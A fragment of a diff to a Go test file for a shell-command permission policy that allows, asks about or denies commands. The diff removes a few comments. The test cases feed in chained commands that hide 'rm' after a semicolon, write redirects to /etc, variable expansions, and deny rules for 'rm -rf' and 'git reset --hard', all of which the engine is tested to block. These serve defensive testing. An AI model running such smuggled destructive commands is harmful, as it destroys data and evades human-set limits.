 		{"A=1 git status; rm x", "", kindDeny, "assignment prefix or bare assignment is not allowed: git status; " + rm},
 		{"rm $x; nice ls", "", kindDeny, "unresolvable word (parameter/arithmetic/brace expansion or $'\\…' escape) in: rm <var>; " + nice},
 		{"rm x > /etc/x", "", kindDeny, rm},
 		{"git commit > /etc/x", "", kindDeny, "write redirect escapes the allowed directories: /etc/x"},
-		// and with the stdin downgrade
 		{"ls | grep x; rm x", "deny", kindDeny, "stdin-fed command downgraded by stdin directive: grep x; " + rm},
 		{"git commit; ls | grep x", "ask", kindAsk, commit + "; stdin-fed command downgraded by stdin directive: grep x"},
 		{"rm x; ls | grep x", "ask", kindDeny, rm},
@@ -1012,8 +944,6 @@ allow grep ANY
 	}
 }
 
-// A reason never changes a decision: the same rules with and without one agree
-// on every command.
 func TestPolicyReasonsKeepDecisions(t *testing.T) {
 	rules := []string{"deny git reset HAS --hard", "deny STDIN grep ANY", "ask git log ANY", "ask rm ANY", "deny rm HAS -rf"}
 	plain, env, _ := policyFixture(t, "allow grep ANY\n"+strings.Join(rules, "\n")+"\n")
@@ -1038,15 +968,13 @@ func TestPolicyReasonsKeepDecisions(t *testing.T) {
 	}
 }
 
-// The starter rules are clean and deny every exec wrapper with a reason, while
-// the keyword `time` is only syntax (docs/ARCHITECTURE.md "Residual risks").
 func TestStarterRules(t *testing.T) {
 	data, err := os.ReadFile("../conf/global-rules.starter")
 	if err != nil {
 		t.Fatal(err)
 	}
 	for _, f := range validateFile("starter", string(data), tierScope{}) {
-		if !strings.Contains(f.msg, "trusted directory does not exist") { // depends on the machine
+		if !strings.Contains(f.msg, "trusted directory does not exist") {
 			t.Errorf("line %d: %s", f.line, f.msg)
 		}
 	}
